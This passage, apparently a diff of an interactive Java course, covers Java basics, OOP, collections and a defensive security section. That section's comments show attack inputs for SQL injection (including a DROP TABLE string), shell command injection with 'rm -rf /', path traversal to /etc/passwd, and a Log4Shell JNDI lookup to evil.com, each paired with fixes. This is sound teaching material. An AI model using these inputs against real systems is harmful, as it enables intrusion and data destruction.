+ body:`<p><code>&amp;</code> AND, <code>|</code> OR, <code>^</code> XOR, <code>~</code> NOT, <code>&lt;&lt;</code>/<code>&gt;&gt;</code> shift (Java also has <code>&gt;&gt;&gt;</code>, unsigned right shift). Used in flags, hashing, crypto, and Android permission masks.</p>`
+ +codeblock(`int perms = 0;\nperms |= 4;    // add READ  (bit 2)\nperms |= 2;    // add WRITE (bit 1)\nSystem.out.println("perms = " + perms);        // 6\nSystem.out.println("has READ? " + ((perms & 4) != 0));`)
+ +`<div class="note"><b>Android ties into this:</b> permission and flag fields (e.g. <code>Intent</code> flags, file modes) are bitmasks — you set and test them with exactly these operators.</div>`,
+ exercise:{prompt:`XOR <code>0xAB</code> with key <code>0xCD</code>, then XOR again to recover it. Print the result (171).`,starter:`int x = 0xAB, k = 0xCD;\n`,solution:`int x = 0xAB, k = 0xCD;\nint c = x ^ k;\nSystem.out.println(c ^ k);`,hint:`XOR twice with the same key returns the original.`}},
+
+{id:'strings',part:'Part 1 — Foundations',module:'Text',title:'String methods',
+ body:`<p><code>String</code> comes with rich methods: <code>.length()</code>, <code>.substring(a,b)</code>, <code>.toUpperCase()</code>, <code>.charAt(i)</code>. All return new values — the original never changes.</p>`
+ +codeblock(`String s = "SecurityLab";\nSystem.out.println("length: " + s.length());\nSystem.out.println("first 8: " + s.substring(0, 8));\nSystem.out.println("upper: " + s.toUpperCase());`),
+ exercise:{prompt:`Take <code>String s = "firewall"</code> and print its length, then its first 4 characters (<code>fire</code>) on the next line.`,starter:`String s = "firewall";\n`,solution:`String s = "firewall";\nSystem.out.println(s.length());\nSystem.out.println(s.substring(0, 4));`,hint:`<code>s.length()</code> and <code>s.substring(0,4)</code>.`}},
+
+/* ===== PART 2 — CONTROL FLOW ===== */
+{id:'conditionals',part:'Part 2 — Control flow',module:'Branching',title:'if / else & ternary',
+ body:`<p>Branch on a <code>boolean</code>. The ternary <code>cond ? a : b</code> is a compact if/else.</p>`
+ +codeblock(`int score = 72;\nif (score >= 90) System.out.println("A");\nelse if (score >= 60) System.out.println("Pass");\nelse System.out.println("Fail");\nSystem.out.println(score >= 50 ? "ok" : "no");`)
+ +`<div class="note warn"><b>Java requires a real <code>boolean</code>:</b> unlike C, <code>if (x)</code> where <code>x</code> is an <code>int</code> won't compile. You must write <code>if (x != 0)</code>. This removes a whole class of accidental-assignment bugs.</div>`,
+ exercise:{prompt:`Set <code>int x = 8;</code> and print <code>big</code> if x &gt; 5 else <code>small</code> using a ternary.`,starter:`int x = 8;\n`,solution:`int x = 8;\nSystem.out.println(x > 5 ? "big" : "small");`,hint:`<code>x > 5 ? "big" : "small"</code>`}},
+
+{id:'switch',part:'Part 2 — Control flow',module:'Branching',title:'switch / case',
+ body:`<p><code>switch</code> dispatches on an int (or String/enum in modern Java). Each <code>case</code> runs to <code>break</code>; omit it and it falls through.</p>`
+ +codeblock(`int day = 3;\nswitch (day) {\n  case 1: System.out.println("Mon"); break;\n  case 2: System.out.println("Tue"); break;\n  case 3: System.out.println("Wed"); break;\n  default: System.out.println("?");\n}`),
+ exercise:{prompt:`<code>switch</code> on <code>int n = 2;</code> — print <code>two</code> for case 2, <code>other</code> in default.`,starter:`int n = 2;\n`,solution:`int n = 2;\nswitch(n){ case 1: System.out.println("one"); break; case 2: System.out.println("two"); break; default: System.out.println("other"); }`,hint:`Each case needs a <code>break;</code>.`}},
+
+{id:'loops',part:'Part 2 — Control flow',module:'Iteration',title:'for, while, do-while',
+ body:`<p>The three loop forms work as in C/C++.</p>`
+ +codeblock(`int sum = 0;\nfor (int i = 1; i <= 5; i++) sum += i;\nSystem.out.println("sum=" + sum);\n\nint n = 16, steps = 0;\nwhile (n > 1) { n /= 2; steps++; }\nSystem.out.println(steps + " halvings");`),
+ exercise:{prompt:`Use a <code>for</code> loop to sum 1..5 and print it (15).`,starter:`int sum = 0;\n`,solution:`int sum = 0;\nfor (int i = 1; i <= 5; i++) sum += i;\nSystem.out.println(sum);`,hint:`Add <code>i</code> to <code>sum</code> each pass.`}},
+
+{id:'foreach',part:'Part 2 — Control flow',module:'Iteration',title:'Enhanced-for, break, continue',
+ body:`<p>The <b>enhanced for</b> (<code>for (int x : array)</code>) walks every element directly. <code>break</code> leaves the loop; <code>continue</code> skips a pass.</p>`
+ +codeblock(`int[] vals = {10, 20, 30, 40};\nint total = 0;\nfor (int x : vals) {\n  if (x == 30) continue;   // skip 30\n  total += x;\n}\nSystem.out.println(total);   // 70`),
+ exercise:{prompt:`Sum <code>int[] a = {1,2,3,4,5}</code> with an enhanced-for, but <code>break</code> once the total passes 6. (Output 10.)`,starter:`int[] a = {1,2,3,4,5};\nint t = 0;\n`,solution:`int[] a = {1,2,3,4,5}; int t = 0;\nfor (int x : a) { t += x; if (t > 6) break; }\nSystem.out.println(t);`,hint:`Add, then <code>if (t > 6) break;</code>.`}},
+
+/* ===== PART 3 — METHODS & CLASSES ===== */
+{id:'methods',part:'Part 3 — Methods & classes',module:'Methods',title:'Methods',
+ body:`<p>A method has a return type, name, parameters, body. In a plain class they're often <code>static</code>.</p>`
+ +codeblock(`static int square(int n) { return n * n; }\nstatic int maxOf(int a, int b) { return a > b ? a : b; }\nSystem.out.println(square(6) + " " + maxOf(3, 9));`),
+ exercise:{prompt:`Write <code>int cube(int n)</code> returning <code>n*n*n</code> and print <code>cube(3)</code> (27).`,starter:`static int cube(int n) {\n  \n}\n`,solution:`static int cube(int n){ return n*n*n; }\nSystem.out.println(cube(3));`,hint:`<code>return n*n*n;</code>`}},
+
+{id:'recursion',part:'Part 3 — Methods & classes',module:'Methods',title:'Recursion',
+ body:`<p>A method calling itself, with a base case.</p>`
+ +codeblock(`static int fact(int n) {\n  if (n <= 1) return 1;\n  return n * fact(n - 1);\n}\nSystem.out.println(fact(5));`),
+ exercise:{prompt:`Write recursive <code>int fib(int n)</code> and print <code>fib(10)</code> (55).`,starter:`static int fib(int n) {\n  \n}\n`,solution:`static int fib(int n){ if(n<2) return n; return fib(n-1)+fib(n-2); }\nSystem.out.println(fib(10));`,hint:`Base case <code>n &lt; 2</code> returns <code>n</code>.`}},
+
+{id:'classes',part:'Part 3 — Methods & classes',module:'Objects',title:'Classes & objects',
+ body:`<p>A <b>class</b> is a blueprint combining fields and methods; an <b>object</b> is an instance made with <code>new</code>.</p>`
+ +codeblock(`class Rectangle {\n  int w;\n  int h;\n  int area() { return w * h; }\n}\n\nRectangle r = new Rectangle();\nr.w = 4;\nr.h = 5;\nSystem.out.println(r.area());`),
+ exercise:{prompt:`Write a class <code>Square</code> with <code>int side;</code> and <code>area()</code> returning <code>side*side</code>. Make one with side 6 and print the area (36).`,starter:`class Square {\n  int side;\n  \n}\n`,solution:`class Square { int side; int area(){ return side*side; } }\nSquare s = new Square(); s.side = 6;\nSystem.out.println(s.area());`,hint:`<code>int area(){ return side*side; }</code>`}},
+
+{id:'constructors',part:'Part 3 — Methods & classes',module:'Objects',title:'Constructors',
+ body:`<p>A <b>constructor</b> (class name, no return type) initializes a new object's fields.</p>`
+ +codeblock(`class Point {\n  int x;\n  int y;\n  Point(int a, int b) { x = a; y = b; }\n  int sum() { return x + y; }\n}\n\nPoint p = new Point(3, 4);\nSystem.out.println(p.sum());`),
+ exercise:{prompt:`Give class <code>Account</code> an <code>int balance;</code> and a constructor <code>Account(int b)</code>. Create <code>new Account(500)</code> and print the balance.`,starter:`class Account {\n  int balance;\n  \n}\n`,solution:`class Account { int balance; Account(int b){ balance = b; } }\nAccount a = new Account(500);\nSystem.out.println(a.balance);`,hint:`<code>Account(int b){ balance = b; }</code>`}},
+
+{id:'encapsulation',part:'Part 3 — Methods & classes',module:'Design',title:'Encapsulation',
+ body:`<p>Mark fields <code>private</code> and expose <code>public</code> getters/setters. The class controls every change to its state — the heart of secure object design.</p>`
+ +codeblock(`class Counter {\n  int value;\n  Counter() { value = 0; }\n  void inc() { value++; }\n  int get() { return value; }\n}\n\nCounter c = new Counter();\nc.inc(); c.inc(); c.inc();\nSystem.out.println(c.get());`)
+ +`<div class="note"><b>Security by design:</b> a <code>BankAccount</code> with a <code>private</code> balance changed only through validating <code>deposit()</code>/<code>withdraw()</code> methods can't be forced into an invalid state by a caller — the object defends its own invariants.</div>`,
+ exercise:{prompt:`Add <code>dec()</code> to <code>Counter</code>. Start at 0, <code>inc()</code> twice, <code>dec()</code> once, print <code>get()</code> (1).`,starter:`class Counter {\n  int value;\n  Counter(){ value = 0; }\n  void inc(){ value++; }\n  int get(){ return value; }\n}\n`,solution:`class Counter { int value; Counter(){ value=0; } void inc(){ value++; } void dec(){ value--; } int get(){ return value; } }\nCounter c = new Counter(); c.inc(); c.inc(); c.dec();\nSystem.out.println(c.get());`,hint:`Add <code>void dec(){ value--; }</code>.`}},
+
+/* ===== PART 4 — OOP ===== */
+{id:'inheritance',part:'Part 4 — Object-oriented Java',module:'Hierarchies',title:'Inheritance',
+ body:`<p>A subclass <code>extends</code> a superclass, inheriting its members and optionally overriding them. Java has single inheritance of classes. <i>(Illustrative.)</i></p>`
+ +staticblock(`class Animal {\n  String name;\n  Animal(String n) { name = n; }\n  String speak() { return name + " makes a sound"; }\n}\n\nclass Dog extends Animal {\n  Dog(String n) { super(n); }\n  @Override\n  String speak() { return name + " barks"; }\n}\n\nDog d = new Dog("Rex");\nSystem.out.println(d.speak());   // "Rex barks"`,'java','illustrative')
+ +`<div class="note"><b><code>super</code></b> calls the parent's constructor or an overridden method. Every class ultimately extends <code>Object</code>.</div>`},
+
+{id:'polymorphism',part:'Part 4 — Object-oriented Java',module:'Hierarchies',title:'Polymorphism & interfaces',
+ body:`<p>A superclass reference can point to any subclass object, and the <b>overridden</b> method runs — dynamic dispatch. <b>Interfaces</b> define a contract that many unrelated classes can implement. <i>(Illustrative.)</i></p>`
+ +staticblock(`interface Shape {\n  double area();   // contract — no body\n}\n\nclass Circle implements Shape {\n  double r;\n  Circle(double radius) { r = radius; }\n  public double area() { return 3.14159 * r * r; }\n}\n\nShape s = new Circle(2.0);   // interface reference\nSystem.out.println(s.area());   // 12.566`,'java','illustrative')
+ +`<div class="note"><b>Program to interfaces, not implementations.</b> It's how Java frameworks (Spring, Android) stay flexible — code depends on the contract, and the concrete class is swapped in at runtime (dependency injection).</div>`},
+
+{id:'abstract',part:'Part 4 — Object-oriented Java',module:'Hierarchies',title:'Abstract & static',
+ body:`<p>An <code>abstract</code> class can't be instantiated and may leave methods unimplemented for subclasses. <code>static</code> members belong to the class itself, not any instance. <i>(Illustrative.)</i></p>`
+ +staticblock(`abstract class Validator {\n  abstract boolean isValid(String input);   // subclasses must implement\n  String check(String in) { return isValid(in) ? "ok" : "reject"; }\n}\n\nclass NotEmpty extends Validator {\n  boolean isValid(String in) { return in.length() > 0; }\n}\n\n// static: shared, no instance needed\nclass MathUtil {\n  static int twice(int n) { return n * 2; }\n}\nSystem.out.println(MathUtil.twice(21));   // 42`,'java','illustrative')
+ +`<div class="note"><b>Template-method pattern:</b> the abstract base defines the skeleton (<code>check</code>), subclasses fill the gaps (<code>isValid</code>) — common in validation and request-handling frameworks.</div>`},
+
+/* ===== PART 5 — COLLECTIONS ===== */
+{id:'arrays',part:'Part 5 — Collections',module:'Arrays',title:'Arrays',
+ body:`<p>A fixed-size, typed, zero-indexed sequence. Java tracks the length (<code>.length</code>) and <b>checks bounds at runtime</b> — out of range throws, never corrupts memory.</p>`
+ +codeblock(`int[] a = {10, 20, 30, 40, 50};\nint sum = 0;\nfor (int x : a) sum += x;\nSystem.out.println("sum=" + sum + " len=" + a.length);`)
+ +`<div class="note"><b>This is the headline difference from C:</b> <code>a[99]</code> on a 5-element array throws <code>ArrayIndexOutOfBoundsException</code> — a clean, safe failure. In C it would silently corrupt memory. The JVM makes buffer overflows impossible.</div>`,
+ exercise:{prompt:`Make <code>int[] a = {3,1,4,1,5}</code>, find and print the maximum (5) with an enhanced-for.`,starter:`int[] a = {3,1,4,1,5};\nint mx = a[0];\n`,solution:`int[] a = {3,1,4,1,5}; int mx = a[0];\nfor (int x : a) if (x > mx) mx = x;\nSystem.out.println(mx);`,hint:`Track the largest seen.`}},
+
+{id:'arraylist',part:'Part 5 — Collections',module:'Generics',title:'ArrayList',
+ body:`<p><code>ArrayList&lt;T&gt;</code> is a growable, generic list — the everyday collection. <code>&lt;T&gt;</code> makes it type-safe: the compiler guarantees only <code>T</code> goes in.</p>`
+ +codeblock(`ArrayList<Integer> list = new ArrayList<Integer>();\nlist.add(10);\nlist.add(20);\nlist.add(30);\nSystem.out.println("size=" + list.size());\nSystem.out.println("first=" + list.get(0));`),
+ exercise:{prompt:`Make an <code>ArrayList&lt;Integer&gt;</code>, add <code>5</code>, <code>10</code>, <code>15</code>, and print its size (3).`,starter:`ArrayList<Integer> list = new ArrayList<Integer>();\n`,solution:`ArrayList<Integer> list = new ArrayList<Integer>();\nlist.add(5); list.add(10); list.add(15);\nSystem.out.println(list.size());`,hint:`<code>list.add(x)</code> three times, then <code>list.size()</code>.`}},
+
+{id:'maps',part:'Part 5 — Collections',module:'Generics',title:'HashMap & generics',
+ body:`<p><code>HashMap&lt;K,V&gt;</code> stores key→value pairs with O(1) lookup. Generics (<code>&lt;K,V&gt;</code>) keep it type-safe. <i>(Illustrative.)</i></p>`
+ +staticblock(`HashMap<String, Integer> ages = new HashMap<>();\nages.put("alice", 30);\nages.put("bob", 25);\nSystem.out.println(ages.get("alice"));   // 30\nSystem.out.println(ages.containsKey("bob"));   // true\n\nfor (String key : ages.keySet())\n    System.out.println(key + " -> " + ages.get(key));`,'java','illustrative')
+ +`<div class="note"><b>Generics are compile-time only</b> (type erasure) — at runtime a <code>HashMap&lt;String,Integer&gt;</code> is just a <code>HashMap</code>. This is why some reflection and deserialization attacks can slip values of the wrong type past the compiler's guarantees.</div>`},
+
+/* ===== PART 6 — ROBUSTNESS ===== */
+{id:'exceptions',part:'Part 6 — Robustness',module:'Error handling',title:'Exceptions',
+ body:`<p>Java signals errors with <b>exceptions</b>. <code>try</code> runs risky code, <code>catch</code> handles failures, <code>finally</code> always runs (cleanup). <i>(Illustrative.)</i></p>`
+ +staticblock(`try {\n    int[] a = {1, 2, 3};\n    System.out.println(a[10]);   // throws ArrayIndexOutOfBounds\n} catch (ArrayIndexOutOfBoundsException e) {\n    System.out.println("caught: " + e.getMessage());\n} finally {\n    System.out.println("cleanup always runs");\n}`,'java','illustrative')
+ +`<div class="note bad"><b>Security pitfall:</b> never leak a raw exception/stack trace to a user — it reveals class names, file paths, and library versions an attacker can use. Catch, log server-side, and return a generic message. And never <code>catch (Exception e) {}</code> silently — swallowed exceptions hide real failures (including security ones).</div>`},
+
+{id:'memorymodel',part:'Part 6 — Robustness',module:'JVM',title:'GC & the JVM',
+ body:`<p>The JVM manages memory for you. Objects live on the <b>heap</b>; the <b>garbage collector</b> reclaims those nothing references anymore. There is no <code>free</code>, no dangling pointer, no double-free.</p>
+ <table class="tbl"><tr><th>C/C++ problem</th><th>Java status</th></tr>
+ <tr><td>Buffer overflow</td><td>Impossible — bounds checked</td></tr>
+ <tr><td>Use-after-free / double free</td><td>Impossible — GC owns lifetime</td></tr>
+ <tr><td>Dangling pointer</td><td>Impossible — no raw pointers</td></tr>
+ <tr><td>Memory leak</td><td>Rare, but possible (lingering references)</td></tr></table>
+ <div class="note"><b>The trade-off:</b> safety and portability cost some speed and control, and GC pauses matter for real-time systems. But for most software the JVM's safety is a huge security win — it removes the entire memory-corruption bug class that dominates C/C++ CVEs.</div>`},
+
+/* ===== PART 7 — SECURITY (Java-specific) ===== */
+{id:'sec-model',part:'Part 7 — Java security',module:'The threat model shifts',title:'Memory-safe — so what breaks?',
+ body:`<p>Because the JVM eliminates memory corruption, Java attackers move <b>up the stack</b>. The dominant Java vulnerabilities are <b>injection</b> and <b>logic/trust</b> flaws, not overflows:</p>
+ <table class="tbl"><tr><th>Class</th><th>Example</th></tr>
+ <tr><td>Injection</td><td>SQL, command, LDAP, expression-language (EL) injection</td></tr>
+ <tr><td>Insecure deserialization</td><td>crafted <code>ObjectInputStream</code> → remote code execution</td></tr>
+ <tr><td>Unsafe lookup/reflection</td><td>JNDI injection (Log4Shell), unchecked <code>Class.forName</code></td></tr>
+ <tr><td>XML</td><td>XXE (external entity) → file read / SSRF</td></tr>
+ <tr><td>Path / access</td><td>path traversal, missing authorization</td></tr></table>
+ <div class="note bad"><b>The mental shift:</b> in C you ask "can this corrupt memory?" In Java you ask "<b>does untrusted data reach a dangerous sink?</b>" — a query, a command, a deserializer, a class loader, an XML parser. Follow the <i>taint</i> from input to sink.</div>`},
+
+{id:'sec-sqli',part:'Part 7 — Java security',module:'Injection',title:'SQL injection',
+ body:`<p>Building a query by string concatenation lets input change the query's structure. The classic Java sink is a JDBC <code>Statement</code>.</p>`
+ +staticblock(`// VULNERABLE — user controls the query\nString user = request.getParameter("u");\nString sql = "SELECT * FROM users WHERE name = '" + user + "'";\nstmt.executeQuery(sql);\n// input:  ' OR '1'='1   →  returns every row\n// input:  '; DROP TABLE users; --   →  destroys the table`,'java','illustrative')
+ +`<p>The fix is a <b>PreparedStatement</b>: the query structure is fixed and parameters are bound separately, so input is always data, never code.</p>`
+ +staticblock(`// SAFE — parameterized\nString sql = "SELECT * FROM users WHERE name = ?";\nPreparedStatement ps = conn.prepareStatement(sql);\nps.setString(1, user);   // bound as data — can't alter the query\nResultSet rs = ps.executeQuery();`,'java','illustrative')
+ +`<div class="note bad"><b>Rule:</b> never concatenate untrusted data into a query. Always parameterize (<code>PreparedStatement</code>, JPA named parameters, an ORM). The same principle covers LDAP and OS-command sinks.</div>`},
+
+{id:'sec-cmdi',part:'Part 7 — Java security',module:'Injection',title:'Command injection',
+ body:`<p>Passing user data into a shell string lets an attacker chain commands.</p>`
+ +staticblock(`// VULNERABLE — shell parses the whole string\nString host = request.getParameter("host");\nRuntime.getRuntime().exec("ping " + host);\n// input:  example.com; rm -rf /   →  runs rm after ping`,'java','illustrative')
+ +staticblock(`// SAFER — no shell, arguments passed as an array (no shell parsing)\nProcessBuilder pb = new ProcessBuilder("ping", "-c", "1", host);\npb.start();\n// 'host' is a single argument; shell metacharacters have no power\n// Best: validate 'host' against an allow-list first.`,'java','illustrative')
+ +`<div class="note bad"><b>Rule:</b> avoid invoking a shell at all. Use the array form of <code>ProcessBuilder</code>/<code>exec</code> so arguments aren't re-parsed, and allow-list the input. Never build a command string from user data.</div>`},
+
+{id:'sec-deser',part:'Part 7 — Java security',module:'Deserialization',title:'Insecure deserialization',
+ body:`<p>Java's native serialization reconstructs arbitrary object graphs from bytes. If those bytes are attacker-controlled, a crafted <b>gadget chain</b> of library classes can execute code <b>during</b> deserialization — the single most dangerous Java vulnerability class.</p>`
+ +staticblock(`// VULNERABLE — deserializing untrusted bytes\nObjectInputStream in = new ObjectInputStream(socket.getInputStream());\nObject obj = in.readObject();   // gadget chain can run code HERE\n// Tools like ysoserial generate payloads from commons-collections,\n// Spring, etc. — no "eval" needed; the class graph does the work.`,'java','illustrative')
+ +`<div class="note bad"><b>Defenses:</b> don't deserialize untrusted data at all — prefer JSON/Protobuf with explicit schemas. If you must, use an <b>allow-list</b> (<code>ObjectInputFilter</code>, JEP 290) of permitted classes, keep gadget-prone libraries patched, and run with least privilege. This is the mechanism behind countless critical CVEs (WebLogic, Jenkins, JBoss).</div>`},
+
+{id:'sec-jndi',part:'Part 7 — Java security',module:'Injection',title:'JNDI injection (Log4Shell)',
+ body:`<p>Some APIs resolve a string into a remote object lookup (JNDI). If an attacker controls that string, they make the JVM fetch and instantiate a remote class — remote code execution. This is exactly <b>Log4Shell</b> (CVE-2021-44228).</p>`
+ +staticblock(`// Log4j evaluated \${...} lookups inside logged strings:\nlog.info("User-Agent: " + request.getHeader("User-Agent"));\n\n// Attacker sends header:\n//   \${jndi:ldap://evil.com/x}\n// Log4j performs a JNDI/LDAP lookup to evil.com and loads a\n// remote class  ->  RCE, just from being logged.`,'java','illustrative')
+ +`<div class="note bad"><b>Lessons:</b> never let untrusted input reach a JNDI lookup or an expression/template evaluator. Log user data as inert data (no interpolation). Keep logging and framework libraries patched — Log4Shell was devastating precisely because logging is everywhere and the sink was hidden inside a library.</div>`},
+
+{id:'sec-path-xxe',part:'Part 7 — Java security',module:'Files & XML',title:'Path traversal & XXE',
+ body:`<p>Two more input-to-sink classes common in Java web apps:</p>
+ <p><b>Path traversal</b> — user-controlled file names with <code>../</code> escape the intended directory:</p>`
+ +staticblock(`// VULNERABLE\nString name = request.getParameter("file");\nnew File("/var/data/" + name);   // name = ../../etc/passwd  -> reads it\n// FIX: canonicalize and verify it stays under the base dir:\nPath base = Paths.get("/var/data").toRealPath();\nPath p = base.resolve(name).normalize();\nif (!p.startsWith(base)) throw new SecurityException("traversal");`,'java','illustrative')
+ +`<p><b>XXE</b> — an XML parser that resolves external entities can be made to read local files or make server-side requests:</p>`
+ +staticblock(`// FIX: disable external entities on the parser\nDocumentBuilderFactory f = DocumentBuilderFactory.newInstance();\nf.setFeature("http://apache.org/xml/features/disallow-doctype-decl", true);\nf.setExpandEntityReferences(false);`,'java','illustrative')
+ +`<div class="note bad"><b>Rule:</b> validate/canonicalize every file path against a base directory, and harden every XML/parser factory (disable DTDs & external entities) — the insecure defaults are the vulnerability.</div>`},
+
+{id:'sec-defense',part:'Part 7 — Java security',module:'Defense',title:'Secure Java & Android',
+ body:`<p>Pulling the Java security posture together:</p>
+ <table class="tbl"><tr><th>Do</th><th>Instead of</th></tr>
+ <tr><td><code>PreparedStatement</code> / ORM params</td><td>string-concatenated SQL</td></tr>
+ <tr><td><code>ProcessBuilder</code> array + allow-list</td><td><code>exec("cmd " + input)</code></td></tr>
+ <tr><td>JSON/Protobuf with a schema</td><td>native deserialization of untrusted bytes</td></tr>
+ <tr><td>Inert logging, patched libs</td><td>interpolating input into logs / lookups</td></tr>
+ <tr><td>Canonicalize paths, harden XML</td><td>trusting file names / parser defaults</td></tr></table>
+ <h3>Android (JVM on the device)</h3>
+ <div class="note"><b>Android-specific:</b> export only the components you mean to (<code>android:exported</code>), protect them with permissions, and treat every <code>Intent</code> as untrusted input. Never hardcode secrets in the APK (they're trivially extracted — you've seen this with tools like <code>apktool</code>/jadx). Use the Keystore for keys, enforce TLS/cert-pinning, and store sensitive data in app-private storage, never world-readable.</div>
+ <div class="note bad"><b>Tooling:</b> SpotBugs + Find-Security-Bugs for static analysis, OWASP Dependency-Check for vulnerable libraries, and the OWASP Top 10 + ASVS as your checklist. Memory safety is free on the JVM — spend your attention on the injection and trust boundaries instead.</div>`},
+
+{id:'cheatsheet',ref:true,part:'Reference',module:'Reference',title:'📘 Cheat sheet',
+ body:`<p>One-screen reference.</p>
+ <h2>Basics</h2>
+ <table class="tbl"><tr><th>Syntax</th><th>Meaning</th></tr>
+ <tr><td><code>System.out.println(x);</code></td><td>print a line</td></tr>
+ <tr><td><code>int</code> / <code>String</code> / <code>boolean</code></td><td>common types</td></tr>
+ <tr><td><code>switch(n){case 1: ... break;}</code></td><td>dispatch</td></tr>
+ <tr><td><code>for (int x : arr)</code></td><td>enhanced-for</td></tr></table>
+ <h2>Objects & collections</h2>
+ <table class="tbl"><tr><th>Form</th><th>Meaning</th></tr>
+ <tr><td><code>class C { int f; C(int x){...} }</code></td><td>class + constructor</td></tr>
+ <tr><td><code>new C(args)</code></td><td>instantiate</td></tr>
+ <tr><td><code>int[] a = {1,2,3};</code></td><td>array (bounds-checked)</td></tr>
+ <tr><td><code>ArrayList&lt;Integer&gt;</code> <code>.add/.get/.size</code></td><td>growable list</td></tr></table>
+ <h2>Security (untrusted → sink)</h2>
+ <table class="tbl"><tr><th>Do</th><th>Not</th></tr>
+ <tr><td><code>PreparedStatement</code> + <code>?</code></td><td>concatenated SQL</td></tr>
+ <tr><td><code>ProcessBuilder</code> array + allow-list</td><td><code>exec("cmd "+in)</code></td></tr>
+ <tr><td>schema'd JSON</td><td>native deserialization of input</td></tr>
+ <tr><td>inert logging, patched libs</td><td>JNDI/EL from input (Log4Shell)</td></tr></table>`},
+
+{id:'quiz',part:'Reference',module:'Assessment',title:'🎯 Quiz',
+ body:`<p>Shuffled questions across Java foundations, OOP, collections, and Java-specific security, Easy → Impossible. First-try score is tracked.</p><div id="quizbox"></div>`,
+ onRender:function(){buildQuizSeq();renderQuizStep();}}
+];
+loadDone();renderSide();renderQuick();updateProgress();go(0);
+</script>
+</body>
+</html>
